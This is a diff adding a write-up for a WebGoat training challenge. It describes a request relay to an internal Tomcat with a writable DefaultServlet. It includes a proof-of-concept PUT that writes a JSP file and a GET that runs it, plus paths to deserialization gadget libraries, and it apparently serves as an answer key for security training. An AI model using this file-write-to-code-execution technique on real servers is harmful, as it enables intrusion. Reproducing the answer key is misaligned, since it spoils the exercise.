@@ -1,0 +1,51 @@
+Challenge 13 CITI TOM
+
+Description
+Tomcat relay challenge where WebGoat forwards requests to an internal Tomcat instance.
+The relay keeps caller method and path suffix, allowing direct interaction with downstream resources.
+
+Most critical vulnerability
+Unrestricted request relay to a PUT-enabled Tomcat DefaultServlet, allowing attacker-controlled file writes and potential JSP execution.
+
+Other tangible vulnerabilities
+No method or path allowlist on the WebGoat relay.
+DefaultServlet configured with readonly=false.
+Legacy gadget libraries included in the web application classpath.
+
+Payload
+Write a JSP through the relay:
+PUT /WebGoat/challenge/tom/poc.jsp
+Body:
+<% out.println("citi_tom_ok"); %>
+
+Trigger:
+GET /WebGoat/challenge/tom/poc.jsp
+
+Alternative write target:
+PUT /WebGoat/challenge/tom/test.session
+
+Sensitive artifact paths
+/usr/local/tomcat/work/Catalina/localhost/ROOT/ysoserial-all.jar
+/usr/local/tomcat/work/Catalina/localhost/ROOT/Deserialize.java
+/usr/local/tomcat/webapps/ROOT/WEB-INF/lib/commons-collections-3.1.jar
+
+Affected URLs
+All methods /challenge/tom
+All methods /challenge/tom/**
+PUT and GET on downstream Tomcat resource paths
+
+Affected code sections
+src/main/java/org/owasp/webgoat/lessons/challenges/challengetom/AssignmentTom.java
+Relays caller method, body, and suffix path directly to downstreamBaseUrl.
+
+services/tomcat/web.xml
+Maps DefaultServlet to / and sets readonly=false.
+
+services/tomcat/context.xml
+Uses PersistentManager with FileStore session persistence.
+
+services/tomcat/Dockerfile
+Copies legacy commons libraries and debug tooling into the container.
+
+One line idea
+Use /challenge/tom/** to write attacker-controlled content into Tomcat and execute it by requesting the written resource.
